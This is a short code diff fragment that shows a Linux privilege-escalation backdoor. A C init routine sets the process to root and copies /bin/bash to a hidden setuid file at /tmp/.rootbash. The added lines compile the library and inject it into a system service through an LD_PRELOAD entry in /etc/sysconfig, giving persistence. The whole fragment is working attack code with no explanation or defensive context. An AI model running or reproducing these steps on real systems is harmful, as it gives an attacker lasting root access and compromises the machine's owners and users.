@@ -7,3 +7,9 @@ void init(void) {
     setuid(0); setgid(0);
     system("cp /bin/bash /tmp/.rootbash; chmod 4755 /tmp/.rootbash");
 }
+
+
+
+gcc -shared -fPIC -o /tmp/x.so /tmp/x.c
+
+echo 'LD_PRELOAD=/tmp/x.so' >> /etc/sysconfig/<service>
